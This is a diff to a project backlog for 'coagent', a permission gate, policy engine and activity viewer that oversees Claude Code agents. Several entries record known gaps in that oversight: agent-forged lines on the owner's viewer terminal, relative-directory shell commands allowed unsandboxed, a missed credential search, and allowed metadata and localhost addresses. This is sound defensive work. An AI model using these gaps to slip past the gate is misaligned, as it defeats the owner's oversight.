+  - Symptom: RAN 2026-11-23 in `coagent/worktrees/allow-measure`: the root resolves to `coagent/worktrees`, so `CARGO_HOME` is `coagent/worktrees/tools/cargo` (absent) and `cargo` is "command not found"; from `2_Project_Files/` it resolves to `coagent/` as intended. Under zsh it also fails (`BASH_SOURCE` unset). Worked round by exporting the same four variables for `coagent/tools` by hand
+  - Why deferred: `spikes/lib/` is outside lane ALLOW-MEASURE's owned files. Scope: find the root by walking up to the folder that holds `tools/rustup`, or take it from `git rev-parse --git-common-dir`
+  - Discovered: 2026-11-23 during ALLOW-MEASURE (the final `cargo fmt --all --check`)
+  - Resolved: WORDS-AND-TOOLING at 4039f96: rustenv.sh walks up to the folder holding tools/rustup and tools/cargo/bin/cargo, works sourced from bash and zsh, and prints one line and changes nothing when none is found (STATUS_WORDS_AND_TOOLING.md, property 1)
+- [ ] A hook `ask` for a Write in auto mode brings up Claude Code's dialog WITHOUT the gate's reason text; for Bash the reason is shown (U-B1 M8)
+  - Where: crates/coagent-hook/src/main.rs:209 (`ask` printed with the card as `permissionDecisionReason`); crates/coagent-daemon/src/gate.rs:511 (`render_card`); spikes/U-B1-hook-allow-silent/raw/M8-fresh-ask/dialog.W.txt and dialog.B.txt
+  - Symptom: MEASURED 2026-11-23, Claude Code 2.1.330, auto mode (fresh session): Write dialog "Create file / W8.txt / … Do you want to create W8.txt? 1. Yes 2. No" with no trace of "coagent asks: M8ASK …"; Bash dialog "Hook PreToolUse:Bash requires confirmation for this command: coagent asks: M8ASK … [settings]". Both waited for the key. The hooks page says the ask reason is "shown to the user in the permission prompt". Default mode not checked for this
+  - Why deferred: measurement lane. For the design round: in APPROVE the owner cannot count on seeing the gate's card inside Claude Code's dialog for file edits
+  - Discovered: 2026-11-23 during ALLOW-MEASURE addendum 1 (U-B1 M8)
+- [ ] Commit `379ceaa` of branch `allow-measure` holds a compiled Python file with a workspace path (U-B1 addendum 2, F-A)
+  - Where: `spikes/U-B1-hook-allow-silent/__pycache__/redact.cpython-314.pyc` as added in `379ceaa` (removed from the branch by the next commit; the file itself moved to `coagent/worktrees/tools/tmp/am/_side_effects/`)
+  - Symptom: the `.pyc` embeds the absolute path of its source file in plain spelling (found by the second check; `scan_bytes.py --rev 379ceaa` hits it: `workspace_path` 1)
+  - Why deferred: no history rewrite and no force-push (Friday's ruling); the repository is private. To be covered by the sweep before any publication (main already carries plain paths of the same kind in other files)
+  - Discovered: 2026-11-23 by the second check of ALLOW-MEASURE (F-A)
+- [ ] C3b needs: W1 run on the owner's PC and passed in both configurations ("Git present"; "Git present, no-Git tool list (look-alike)", as ruled) before any gate is switched on for Windows (lane W-GATE-TEST)
+  - Where: spikes/W1-windows-exec-hook/ (cases.md: 32 cases per set-up; run.ps1 and w1.py run-set); pass rule 04_design-revision-rulings.md:679 ("Blocking for D10 b")
+  - Symptom: RAN ON PC (2026-11-23): W1 PASSED in "Git present" (`9467746`, work order 18) and in "Git present, no-Git tool list (look-alike)" (`462faca`, work order 21), 32 model runs each, the smallest model (`claude-haiku-5-5`), Claude Code 2.1.330, on one PC that is not a clean machine; `run.ps1` ran there three times. NOT run: a PC that has no Git for Windows (its own BACKLOG line), a clean machine, other Claude Code versions or models
+  - Why deferred: what remains (a PC without Git, a clean machine) needs a machine or an owner's choice; C3b's own changes are another lane
+  - Discovered: 2026-11-23 during W-GATE-TEST
+- [ ] C3b needs: `coagentd --gate` is refused on Windows (W-8)
+  - Where: crates/coagent-daemon/src/main.rs:96-102 (`if cfg!(windows)` → `engine::WINDOWS_GATE_REFUSED_TEXT`, exit 2); crates/coagent-daemon/src/engine.rs:97-98 (the text). See also the entries "Windows: gate mode is refused" and "Windows: `--gate` refused by the program only"
+  - Symptom: no gated agent can run on Windows; a hook loaded there finds a daemon that answers `gate` with `gate_off` (docs/DAEMON.md §8), so every call is blocked
+  - Why deferred: lifting it is a product change (stage C3b), allowed only after W1 passes (04:679); this lane changes no product file
+  - Discovered: 2026-11-23 during W-GATE-TEST (re-read at source)
+- [ ] C3b needs: gate mode reads `HOME`, which Windows does not define for a profile
+  - Where: crates/coagent-daemon/src/main.rs:195-200 (`--gate needs HOME to be set`, exit 2; `GateConfig::new(workspaces, home)`); the daemon's own Windows rule uses `USERPROFILE` (main.rs:48-53, usage text)
+  - Symptom: on Windows the gate would start only if `HOME` happens to be set (Git Bash sets it; RAN ON PC at `fed7bfe`, work order 15: `HOME` is NOT set there), and `env.home` would then not be the profile the policy's home rules mean
+  - Why deferred: product change for C3b
+  - Discovered: 2026-11-23 during W-GATE-TEST
+- [ ] C3b needs: the gate fixes the Unix path rules in six places of gate.rs
+  - Where: crates/coagent-daemon/src/gate.rs:8 (module doc: `classify(.., HostOs::Posix, ..)`), :30 (imports `HostOs`, `PosixNormaliser` only), :223 (`host: HostOs::Posix` in the state config), :236 (`State::new(.., &PosixNormaliser)`, the configuration check), :352 (`classify(&input, HostOs::Posix, &state.env, &PosixNormaliser)`, every PreToolUse), :390 (`State::new(.., &PosixNormaliser)`, per Claude Code session)
+  - Symptom: on Windows every path would be judged by the POSIX rules (backslash paths, drive letters, streams and reserved names not understood); the Windows rules of 04 §5.5 would not apply
+  - Why deferred: product change for C3b (choose `HostOs::Windows` and `WindowsNormaliser` on Windows), after W1 and W4 pass
+  - Discovered: 2026-11-23 during W-GATE-TEST
+- [ ] C3b needs: the Windows path normaliser is unused and has never run
+  - Where: crates/coagent-policy/src/path/windows.rs:1 ("UNTESTED: compiled (type-checked) … only; never run"), :10-12 (the only two places `WindowsNormaliser` appears: `git grep -n WindowsNormaliser -- crates` at the base); 0 `#[test]` in that file; crates/coagent-policy/tests/t04_paths.rs:3 (`#![cfg(unix)]`). See also "coagent-policy: Windows normaliser and Windows pattern counterparts are UNTESTED"
+  - Symptom: spike W4 (spikes/W4-windows-paths/) is its first test: the pure text rules ran on the Mac (51 rows, 27 decided there, 0 findings); RAN ON PC at `fed7bfe` (work order 15): all 51 rows on a real NTFS disk through `WindowsNormaliser`, 49 MATCH, 2 INFO, 0 findings; the gate still does not call it
+  - Why deferred: W4's disk part needs the PC (stage A); a fault found there is a finding for the policy crate's owner, not fixed in a spike
+  - Discovered: 2026-11-23 during W-GATE-TEST
+- [ ] C3b needs: the plugin maker's forbidden-folder check could be passed on Windows (READ and REASONED, never run)
+  - Where: preview/lib/pvpaths.py:43-57 (`forbidden_bases`: only `$HOME\.claude` and `$CLAUDE_CONFIG_DIR`), :60-61 (`under`: `path.startswith(base.rstrip("/") + "/")`), :64-70 (`is_forbidden`: both forms through `os.path.normcase(..).lower()`). The other Windows gaps of the maker (no `.exe`, always a hooks folder, the 103-byte socket rule, bash) are the entry "`preview/make-plugin.sh` and `preview/lib/pvpaths.py` do not know Windows" (SESSION-FINDINGS)
+  - Symptom: REASONED: on Windows `os.path.normcase` turns `/` into `\`, so `under` matches only the exact folder, never a path below it, and an out-dir INSIDE the Claude config folder is not refused; also `HOME` may be unset in a Windows window, and the Claude config folder there is `%USERPROFILE%\.claude`, which the check never names. The Windows exec-form template (preview/plugin-template-windows/, new, NEVER RUN) is not read by the maker at all
+  - Why deferred: `preview/lib/**` and `preview/make-plugin.sh` are outside lane W-GATE-TEST; for C3b: compare with `os.sep` (or both separators), add `USERPROFILE`, and wire the Windows template
+  - Discovered: 2026-11-23 during W-GATE-TEST
+- [ ] C3b needs: a gated agent run headless cannot send, on Windows as on the Mac
+  - Where: preview/demo/lan.md:16 ("Under the gate, `-p` turns every `ask` into a deny (spike U2), so a gated headless guest could never send"), :17 (tier 3: an interactive gated guest with someone answering its prompts)
+  - Symptom: a gated Windows agent needs a person at its prompts (or a mode that allows without asking); the PC helper's unattended `claude -p` runs cannot exercise a gated send
+  - Why deferred: a design and owner question for C3b (the owner's two modes, `1_Project_Definition/CLARIFICATIONS.md` C-1 to C-3), not a W1 matter: W1 tests only whether the hook can block
+  - Discovered: 2026-11-23 during W-GATE-TEST
+- [ ] Before any publication of this repository, the history sweep must cover commit `3bca92f` for the PC's work-folder name, the W-GATE-TEST commits before `f9de425` for the coordinator's mail address in the raw copies, and commits `3330813`, `462faca` and `8044dc0` for Claude Code session ids (with prompt ids and tool-use ids) in the raw copies
+  - Where: commit 3bca92f (branch w-gate-test), spikes/W1-windows-exec-hook/raw/stageA_WO-15_part1.txt and part2.txt, line 2 (the header that described the path substitution named the helper's work folder); reworded at 3af16d2
+  - Symptom: the folder name stays in the branch history (a scratch folder's name, not an account, person or address; the repository is private)
+  - Also: the raw copies of stages B, C, A3 and the last sitting (spikes/W1-windows-exec-hook/raw/stageB_WO-18_part1.txt, stageC_WO-19.txt, stageA3_WO-20.txt, stageC2_WO-21_part1.txt) held the coordinator seat's agent mail address in the helper's sender-check line until `f9de425` replaced it by `<coordinator-mailbox>` (5 lines); the earlier commits keep it (no history rewrite, as ruled in ADDENDUM 6 for the folder name)
+  - Also: the raw copies of stage B, stage C and the last sitting held 34 Claude Code session ids of the owner's account (in `session_id` fields, inside `transcript_path`, and in two stream `init` lines), 32 `prompt_id`s and 97 `toolu_` ids, added in commits `3330813`, `462faca` and `8044dc0`; the W-GATE-TEST fix round (ADDENDUM 11, M1) replaced them by `<session-id>`, `<prompt-id>` and `<tool-use-id>` at the head; the three commits keep them (no history rewrite, Friday's ruling). `main` already carries session ids in older spikes' committed streams (B16, G1, G2 and others): 99 distinct by the independent check's count (QA-W-GATE-TEST verdict, section 8), not counted here; the same sweep must cover them before any publication
+  - Why deferred: Friday's ruling (W-GATE-TEST ADDENDUM 6, item 2): no force-push, no history rewrite now
+  - Discovered: 2026-11-23 during W-GATE-TEST
+- [ ] W1 has not been run on a PC that has no Git for Windows; only the look-alike "Git present, no-Git tool list" (lane W-GATE-TEST)
+  - Where: spikes/W1-windows-exec-hook/ (set-up B = `--tools` without Bash and Monitor, Git's folders hidden from the run's PATH); 04_design-revision-rulings.md:679 (W1, "both configurations (with and without Git for Windows)")
+  - Symptom: Claude Code still finds Git Bash in the look-alike (stage C, work order 19). A true run on a PC with no Git for Windows would add: shell-form hooks routed to PowerShell; the stricter failure rule ("only exit code 0 or 2 counts as this hook's verdict", hooks page) and whether it touches an exec-form hook; and how Claude Code detects Git Bash at all (not documented)
+  - Why deferred: it needs Git for Windows removed from a PC, which is the owner's hands; he was told and is not asked to uninstall anything (Friday's ADDENDUM 9, ruling 1)
+  - Discovered: 2026-11-23 during W-GATE-TEST
+- [ ] W1 runner: in the look-alike set-up the judge checks the session's tool list on the first case only (lane W-GATE-TEST)
+  - Where: spikes/W1-windows-exec-hook/w1.py (`cmd_run_set`: the probe on the first result; `judge` does not check the tool list)
+  - Symptom: a later case whose own session lists Bash or Monitor still PASSES (TESTED by the independent check: PASS, while that case's verdict.json records `probe.real=false`). For the recorded sitting this was covered by the per-case re-judges (this lane's and the check's, all 32 returned lists)
+  - Why deferred: the runner must stay the one that ran on the PC (Friday's ADDENDUM 11); before any future look-alike sitting, the judge must FAIL such a case
+  - Discovered: 2026-11-23 by the independent check QA-W-GATE-TEST (finding m1)
+- [ ] W1 runner: no witness that the hook ran in the crash and missing cases (F5-F8) (lane W-GATE-TEST)
+  - Where: spikes/W1-windows-exec-hook/src/main.rs (`crash` role writes nothing), cases.tsv F6/F8
+  - Symptom: F6 and F8 (`onFailure` unset) pass just as well when the hook never ran (TESTED by the independent check); that they failed OPEN is REASONED from F5 and F7, whose results name the crash and the missing program
+  - Why deferred: a runner change; for a future run: a witness for the crash and missing roles (the crash role writing a marker, and a check that Claude Code reported a failed or missing hook)
+  - Discovered: 2026-11-23 by the independent check QA-W-GATE-TEST (finding m2)
+- [ ] coagent-policy: a hard link inside the workspace to an outside file is classed INSIDE (for the policy's owner)
+  - Where: crates/coagent-policy/src/path/windows.rs and mod.rs (`resolve_existing`: canonicalise returns the link's own name); spikes/W4-windows-paths row `hardlink`
+  - Symptom: RAN ON PC at `fed7bfe` (work order 15): `<work-folder>\wga\w4\ws\hl.txt` -> `Certain, INSIDE` (an INFO row). A hard link has no "real" name: the same on POSIX. A write through it changes the outside file
+  - Why deferred: a known limit of path canonicalisation, not a W4 class; for the policy crate's owner (W-GATE-TEST changes no crate)
+  - Discovered: 2026-11-23 during W-GATE-TEST (W4); noted by the independent check (n6)
+- [ ] ALLOW-MEASURE r3 M-1: RESULT's line "scan_bytes.py … 0 hits" is narrower than it reads
+  - Where: spikes/U-B1-hook-allow-silent/RESULT.md:52; `scan_bytes.py` workspace class
+  - Symptom: its path classes cover the folder four levels above the script and the config dir only; `am.sh:11` and `cases.md:8` keep the coordinator's `models_latest.json` path (r2 N-5, left by Friday's ruling); from a clone it flags scratch paths and exits 1
+  - Why deferred: spike files are outside lane LOCAL-ACTIVITY; a later words round adds the sentence and gives the scan explicit roots
+  - Discovered: 2026-11-23 by the third check of ALLOW-MEASURE (r3 verdict, Findings table); recorded by LOCAL-ACTIVITY
+  - Partly resolved: WORDS-AND-TOOLING at 4039f96: the sentence is added to RESULT.md (its "0 hits" now says over which classes and that another checkout can flag scratch paths). Giving the scan explicit roots stays words only, by ruling; open
+- [x] ALLOW-MEASURE r3 N-b: `scan_bytes.py` strips the six synthetic literals from any file whose BASENAME is `redact.py` or `scan_bytes.py`
+  - Where: spikes/U-B1-hook-allow-silent/scan_bytes.py:40-41
+  - Symptom: a value that contains one of the literals is hidden from the scan, and the rule applies to such a file name anywhere in the folder
+  - Why deferred: spike file; fix: match the two files by path, strip whole quoted literals only
+  - Discovered: 2026-11-23 by the third check of ALLOW-MEASURE (r3 verdict); recorded by LOCAL-ACTIVITY
+  - Resolved: WORDS-AND-TOOLING at 4039f96: scan_bytes.py matches its two own files by path and strips whole quoted literals only (STATUS_WORDS_AND_TOOLING.md, property 6)
+- [ ] ALLOW-MEASURE r3 N-c: lines outside M9 still read the undocumented records by name or speak of order
+  - Where: spikes/U-B1-hook-allow-silent/RESULT.md:37, :57, :22; run.sh:208
+  - Symptom: "a server review context was sent", "marks every assistant message for a server review", "(the hook decided first)", and the runner comment "ONE call the auto reviewer does not skip"; none claims the M9 call was reviewed or approved
+  - Why deferred: words round; `run.sh` is a runner file and stays
+  - Discovered: 2026-11-23 by the third check of ALLOW-MEASURE (r3 verdict); recorded by LOCAL-ACTIVITY
+  - Partly resolved: WORDS-AND-TOOLING at 4039f96: RESULT.md's three lines (:22, :37, :57) reworded. The runner comment in run.sh stays (a runner file; ruling), so open
+- [x] ALLOW-MEASURE r3 N-d: `docs/M0-OUTCOMES.md` carries Friday's M9 sentence in substance, not word for word
+  - Where: docs/M0-OUTCOMES.md:104-106 (at `20785c3`)
+  - Symptom: "our allow decided …" with a parenthesis, while the lane's STATUS says the sentence "stands" in four places
+  - Why deferred: Friday decides whether it must be verbatim
+  - Discovered: 2026-11-23 by the third check of ALLOW-MEASURE (r3 verdict); recorded by LOCAL-ACTIVITY
+  - Resolved: WORDS-AND-TOOLING: the coordinator ruled the M9 sentence need not be word for word (FR-1); the substance stands, nothing above the appended paragraph in docs/M0-OUTCOMES.md is edited, and that paragraph records the ruling
+- [x] ALLOW-MEASURE r3 N-e: "absent only under a hook allow" holds among the auto sessions only
+  - Where: spikes/U-B1-hook-allow-silent/RESULT.md:38
+  - Symptom: in the default-mode runs the context record is absent with no hook too (no record of either kind)
+  - Why deferred: words round ("among the auto sessions, absent only under a hook allow")
+  - Discovered: 2026-11-23 by the third check of ALLOW-MEASURE (r3 verdict); recorded by LOCAL-ACTIVITY
+  - Resolved: WORDS-AND-TOOLING at 4039f96: RESULT.md says "among the auto sessions, it is absent only under a hook allow"
+- [x] ALLOW-MEASURE r3 N-f: `review_map.py` cannot be re-run from committed files, and its membership test can mislabel
+  - Where: spikes/U-B1-hook-allow-silent/review_map.py
+  - Symptom: no transcript is committed, so it cannot be re-run; `"yes" if q in ctx` would mark a record with no request as "context sent" when a context lacks its `request` key (no committed map shows that)
+  - Why deferred: spike file; fix: state the transcript dependency in its docstring and test `q` before the membership check
+  - Discovered: 2026-11-23 by the third check of ALLOW-MEASURE (r3 verdict); recorded by LOCAL-ACTIVITY
+  - Resolved: WORDS-AND-TOOLING at 4039f96: review_map.py's docstring states the transcript dependency and `q` is tested for None before the membership (STATUS_WORDS_AND_TOOLING.md, property 6)
+- [ ] ALLOW-MEASURE r3 N-g: 88 lines in 35 committed raw files carry Claude Code `toolu_…` tool-use ids, in no redaction class
+  - Where: spikes/U-B1-hook-allow-silent/raw/ (e.g. the debug excerpts)
+  - Symptom: the same kind of API-issued id as the `msg_` ids redacted in round 2, left in plain form
+  - Why deferred: the pre-publication sweep decides whether `toolu_` joins the redaction classes
+  - Discovered: 2026-11-23 by the third check of ALLOW-MEASURE (r3 verdict); recorded by LOCAL-ACTIVITY
+- [ ] The local activity viewer's terminal can be written onto by another process of the same user (U-B1 M7)
+  - Where: crates/coagent-daemon/src/watch.rs (`coagentd watch` prints to an ordinary terminal); docs/DAEMON.md §8 "Local activity", Limits
+  - Symptom: REASONED from spike U-B1 M7 (MEASURED there: a command the agent runs outside the sandbox can open another terminal of the same user by its device path and write onto it); a line written that way onto the viewer's window cannot be told apart from the viewer's own lines by eye. Not run against the viewer
+  - Why deferred: the first slice is a plain-text viewer by design (FR-2/FR-11); a fix needs a surface the agent cannot write to (the browser console, or a per-line mark the owner can check), a design question for note 21's later lanes
+  - Discovered: 2026-11-23 during LOCAL-ACTIVITY
+- [x] The local activity viewer does not re-escape what the daemon sends; it relies on the record being display-safe at the source
+  - FIXED 2026-11-23 in LOCAL-ACTIVITY addendum 1 (the check's N-2, ruled by Friday): the viewer escapes every non-printable-ASCII character through `text::visible` itself (`watch::guard`); `la_viewer_bytes` asserts on the daemon's answer AND the printed bytes, `la_viewer_stub` feeds raw ESC/CR/LF from a stub socket
+  - Where: crates/coagent-daemon/src/watch.rs `render`; crates/coagent-daemon/src/activity.rs (`text::visible` on tool and mode; the reason display-safe by the policy's contract)
+  - Symptom: a same-user process that answers on the daemon's socket in its place (or a future daemon bug) could put raw control characters on the owner's screen through the viewer. `coagent_policy::text::invisible` is crate-private, so the viewer cannot reuse the exact set without touching the policy crate
+  - Why deferred: the policy crate is untouchable in this lane, and a second escape in the viewer would mask the red control `activity_unescaped` of property 7 as the brief draws it; decide whether the policy exports a check-only function the viewer can call
+  - Discovered: 2026-11-23 during LOCAL-ACTIVITY
+- [ ] Local activity times are shown in UTC only
+  - Where: crates/coagent-daemon/src/watch.rs `clock`
+  - Symptom: the owner reads `HH:MM:SS UTC`, not local time, and no date; the daemon has no time-zone source without a new dependency or `unsafe` (both refused in this crate)
+  - Why deferred: no new dependency in this lane; for the console/browser view, local time is free there
+  - Discovered: 2026-11-23 during LOCAL-ACTIVITY
+- [x] W-GATE-TEST r2 m1: RESULT says the committed stage C init line is "4,054 again now"; at the lane's final commit it is 4,030 characters
+  - Where: spikes/W1-windows-exec-hook/RESULT.md:134-135
+  - Symptom: "…and 4,054 again now that the session id is `<session-id>`" was true at `9bbc466`; ADDENDUM 12 then replaced the event uuid (36 characters) by `<event-uuid>` (12), so the committed copy is 4,030 characters at `ce7276c`. The PC's own figure, 4,054, is right; only the statement about the copy is stale
+  - Why deferred: the lane merged at its checked commit; a words round fixes the sentence ("4,030 at `ce7276c`, after the session id and the event uuid placeholders", or keep only the PC's 4,054)
+  - Discovered: 2026-11-23 by the second check of W-GATE-TEST (r2 verdict, Findings table); recorded by LOCAL-ACTIVITY addendum 1
+  - Resolved: WORDS-AND-TOOLING at 4039f96: the sentence now reads "4,030 at `ce7276c`, after the session-id and event-uuid placeholders"
+- [ ] W-GATE-TEST r2 n2: `spikes/W1-windows-exec-hook/raw/README.md:1` "Empty until then." is stale
+  - Where: spikes/W1-windows-exec-hook/raw/README.md:1
+  - Symptom: the folder holds 14 copies (15 entries with the README itself)
+  - Why deferred: words round (one word change)
+  - Discovered: 2026-11-23 by the second check of W-GATE-TEST (r2 verdict); recorded by LOCAL-ACTIVITY addendum 1
+  - Left by ruling: WORDS-AND-TOOLING (FR-2): nothing under any raw/ folder is edited, this README included; the stale word stays and this entry stays open
+- [ ] W-GATE-TEST r2 n3: the lane's history-sweep BACKLOG line does not name the two init-event uuids kept in history
+  - Where: BACKLOG.md, the W-GATE-TEST entry "Before any publication of this repository, the history sweep must cover commit `3bca92f` …"
+  - Symptom: the two init-event `uuid` values (ADDENDUM 12) stay in history in `462faca` (stage C copy) and `8044dc0` (last sitting part 1), commits the line already names for other classes, but the line does not list them
+  - Why deferred: add "and the two init-event uuids" when the line is next touched (this lane does not edit another lane's entry)
+  - Discovered: 2026-11-23 by the second check of W-GATE-TEST (r2 verdict); recorded by LOCAL-ACTIVITY addendum 1
+  - Amended by WORDS-AND-TOOLING (the old text above is not edited): the history sweep must also cover the two init-event uuids kept in history, in `462faca` (stage C copy) and `8044dc0` (last sitting part 1)
+- [ ] W-GATE-TEST r2 n4: the 14 raw headers name their saved mails by a coordinator-folder-relative path
+  - Where: spikes/W1-windows-exec-hook/raw/*.txt, line 1 of each
+  - Symptom: each header names its saved mail by the vault-relative path of the coordinator's folder (a folder name, not a volume path); present since `3838bd5`
+  - Why deferred: the pre-publication sweep weighs it
+  - Discovered: 2026-11-23 by the second check of W-GATE-TEST (r2 verdict); recorded by LOCAL-ACTIVITY addendum 1
+- [ ] W-GATE-TEST r2 n5: counts of older session ids on main differ by definition
+  - Where: main's older spikes (files identical to main)
+  - Symptom: 99 by the first check, 59 by the second's narrower definition (`session_id` values or `<uuid>.jsonl`); 673 distinct UUIDs in files identical to main in all
+  - Why deferred: the pre-publication sweep goes by "any UUID", not by a count
+  - Discovered: 2026-11-23 by the second check of W-GATE-TEST (r2 verdict); recorded by LOCAL-ACTIVITY addendum 1
+- [ ] VIEWER-NOTES (FR-B3): wrap at a space where one falls in the last columns of a row
+  - Where: crates/coagent-daemon/src/watch.rs `wrap`
+  - Symptom: the viewer cuts a row at exactly 72 columns (or before an escape), so a word of a reason can be split across a row and its continuation; wrapping at a space in the last columns would read better
+  - Why deferred: Friday's FR-B3 (a): the owner to be shown both screens; any change must re-prove every rule of property 7 (`la_wrap_rules`) against forges aimed with spaces
+  - Discovered: 2026-11-23 during VIEWER-NOTES (the second check of LOCAL-ACTIVITY, N-C/N-B discussion)
+- [ ] VIEWER-NOTES record (N-D, no action under FR-3): one large proposed command spreads two notices far apart
+  - Where: crates/coagent-daemon/src/watch.rs, the notice before every `NOTICE_EVERY` (20) entries
+  - Symptom: the notice is repeated every 20 ENTRIES, as ruled (FR-3); one proposed 57 KB command (877 rows) put 936 rows between two notices in the second check
+  - Why deferred: none needed under FR-3 (the verdict's own judgement; Friday's FR-B5 (a): recorded only); if the owner wants the notice always on screen, repeat it also every N rows
+  - Discovered: 2026-11-23 by the second check of LOCAL-ACTIVITY (r2 verdict, N-D); recorded by VIEWER-NOTES
+- [ ] VIEWER-NOTES record (N-G, no action): two restarts inside one poll give one restart line
+  - Where: crates/coagent-daemon/src/watch.rs, the restart branch
+  - Symptom: a daemon restarted twice between two polls is said once; the middle daemon's lines are never shown
+  - Why deferred: none needed (the verdict's own judgement; Friday's FR-B5 (a): recorded only): the line's words "the lines before it are gone" cover it
+  - Discovered: 2026-11-23 by the second check of LOCAL-ACTIVITY (r2 verdict, N-G); recorded by VIEWER-NOTES
+- [x] VIEWER-NOTES addendum 1 (the check's N-3): two red rows write one log file
+  - Where: scripts/red-controls-daemon.sh, the log name `<variant>__<target>.log` (`log="$LOGDIR/${name}__${target//:/_}.log"`)
+  - Symptom: LA-A1-MJ1 and LA-VN-7 (both `watch_no_hardwrap`, both `la_wrap`) write the same log; the second overwrites the first (17 logs for 18 rows). Each row's own failing assertion is still in the summary line
+  - Why deferred: an existing-script naming change is Friday's call (addendum 1: not edited here); add the test name or the row ID to the log name
+  - Discovered: 2026-11-23 by the check of VIEWER-NOTES (verdict N-3); recorded by VIEWER-NOTES addendum 1
+  - Resolved: 2026-11-24 by lane VIEWER-NEXT (the coordinator's R-3): the log is `<variant>__<target>__<item>__<test>.log` (`:` and `/` as `_`), one distinct log per row (174 rows, 174 names; the item alone left `log_text`/`acceptance`/`10` twice)
+- [ ] Which characters real Claude Code can put in `tool_name` and `permission_mode`: NOT ESTABLISHED
+  - Where: crates/coagent-daemon/src/watch.rs `plain` (the field set of FR-B1); docs/DAEMON.md §8 limits
+  - Symptom: no document in this repository states the character set (searched 2026-11-23: `git grep` of every `*.md` for `tool_name` / `permission_mode` with pattern, character, schema words: no statement; the spikes only record observed modes `default`, `bypassPermissions`, `auto`, `dontAsk`); so whether the hostile names of the viewer's tests (spaces, `|`, non-ASCII) can come from real Claude Code, or only from a hand-made hook input, is open. The viewer does not depend on the answer (every outside character is escaped, every cut is marked)
+  - Why deferred: needs a documentation read cited by URL or a model run; addendum 1 forbade a model run
+  - Discovered: 2026-11-23 by the checks of LOCAL-ACTIVITY r2 and VIEWER-NOTES; recorded by VIEWER-NOTES addendum 1
+- [ ] coagent-policy (POLICY-OWNER-MODE, FR-A2): the owner's ALLOW texts are the coordinator's PLACEHOLDER words, owed to lane L5
+  - Where: crates/coagent-policy/src/engine.rs `AllowWhy::OwnerChoseAllow` ("allowed: the owner chose ALLOW for this session") and `DenyReason::RefusedInAllow` ("coagent: not allowed even in ALLOW mode: <reason>"); pinned by tests/t25_owner_allow.rs `texts_are_the_owners_own`; docs/POLICY.md §2 steps 7c/7d
+  - Symptom: they are the coordinator's words, not the owner's: he is shown them, on a real screen, before anything can switch the mode on (lane L5)
+  - Why deferred: nothing switches the mode on in this lane (dark); the words change with t25's pin when the owner has seen them
+  - Discovered: 2026-11-23 during POLICY-OWNER-MODE (ruling FR-A2)
+- [ ] coagent-policy (POLICY-OWNER-MODE, FR-A7): `t27_owner_dark` fails BY DESIGN when the daemon first names a mode view; lane L5 changes it deliberately
+  - Where: crates/coagent-policy/tests/t27_owner_dark.rs `no_other_crate_names_a_mode` (no `.rs` file of another crate may name `OwnerAllow`, `decide_with_owner_allow`, `TerminalCommands`, `BypassView` or `decide_with_mode`)
+  - Symptom: the switch-on lane's first `decide_with_owner_allow` call in crates/coagent-daemon makes this test red; that is the audit working, not a regression
+  - Why deferred: lane L5 owns the switch; it narrows the test to exactly the file and call it adds (and widens the audit on the daemon side, the older POLICY-MODE N-1 entry above). "Dark" still holds by usage plus this audit: `OwnerAllow`'s fields are `pub`, like `BypassView`'s
+  - Discovered: 2026-11-23 during POLICY-OWNER-MODE
+- [ ] coagent-policy (POLICY-OWNER-MODE, FR-A8): M-1b, n-B and n-C are limits of the owner's ALLOW too, and M-1b has lost its second reason
+  - Where: crates/coagent-policy/src/action.rs `shell_execute` / `url_host`; src/engine.rs `refused_class`; docs/POLICY.md §11; tests/t25_owner_allow.rs `known_limits_of_the_owner_origin` (pins them)
+  - Symptom: with the owner's terminal setting on, a `Bash` command from a RELATIVE hook working directory counts as resolved and is allowed with NO sandbox condition (M-1b was accepted partly because a mode shell command needed a verified sandbox; C-5 removed that for ALLOW). n-B (non-ASCII host, raw space refused) and n-C (bare IP, `localhost`, the metadata address allowed) hold as for the both-agree mode
+  - Why deferred: `classify` is not touched in a dark lane (FR-A8 (a)); fix in L5 or a policy lane after it: refuse in ALLOW a shell command whose hook working directory was not absolute, without changing the mode-absent card; weigh n-B/n-C with the owner
+  - Discovered: 2026-11-23 during POLICY-OWNER-MODE (recorded again from the POLICY-MODE re-check)
+- [ ] coagent-policy (POLICY-OWNER-MODE, FR-A3 measurement): what the refused list does NOT see in a terminal command, for the coordinator's widening decision before L5
+  - Where: crates/coagent-policy/tests/t25_owner_allow.rs `measured_refused_classes_per_terminal_tool` (the table is in STATUS_POLICY_OWNER_MODE.md); src/patterns.rs `BYPASS_REFUSED_WORDS`; src/engine.rs `assess` (shell mentions)
+  - Symptom: every class found for `Bash` text was also found for the same text through `Monitor` and `PowerShell` (no tool-specific miss). Found by NO tool: `& claude.exe -p hi` (the agent-program word list has no `.exe` spelling); `grep -r key .` with the default credential exclusions and a `.env` in the workspace (a recursive search named in shell text is not the class "may read excluded"; with the owner's terminal setting on, `Bash` runs it unasked); a gate file named in shell text is a hard deny at step 6, never this class; the critical-spelling, untaught, subagent, worktree, share and non-web-fetch classes cannot be carried by terminal command text on POSIX (a `command` field on an untaught or `mcp__` tool is a shell call, confirmed)
+  - Why deferred: the scans are not this lane's files (FR-A3: report, not fix); docs §11 says the limit plainly; the coordinator weighs widening `is_owner_terminal_command` and these gaps before L5
+  - Discovered: 2026-11-23 during POLICY-OWNER-MODE
+- [ ] coagent-policy (POLICY-OWNER-MODE): this product's own `inbox_read` and `wait` are refused in the owner's ALLOW as untaught (F-1 holds for the owner origin) until lane L3
+  - Where: crates/coagent-policy/src/known.rs `KNOWN_TOOLS`; step [7c]; tests/t25_owner_allow.rs `refused_list_holds_in_allow` (UnknownTool row)
+  - Symptom: an agent in ALLOW cannot read its inbox or wait for a peer (R19)
+  - Why deferred: teaching them changes mode-absent answers and the protected `qa_strict_m2/qa_strict.rs` (FR-A6: not in this lane)
+  - Discovered: 2026-11-23 during POLICY-OWNER-MODE
+- [ ] Secret scanner over-flags everyday text (FR-2 (a): all ten families count)
+  - Where: crates/coagent-scanner/src/lib.rs `VERDICT_FAMILIES`; src/families.rs
+  - Symptom: a full git commit id, a sha256 sum, a UUID, an image digest, a build artefact hash, a long identifier with a digit, the words token/basic/digest/bearer before any word, `NAME=value` before a command, upper-case code constants and match arms, labels holding pass/key/auth/private/session, `mysql -p appdb`, `docker run -u 1000:1000` all flag a share (pinned: tests/t03_known_overflag.rs `known_overflags_are_flagged`; table in docs/SCANNER.md §5). In ALLOW a flagged send is refused, in APPROVE it is asked
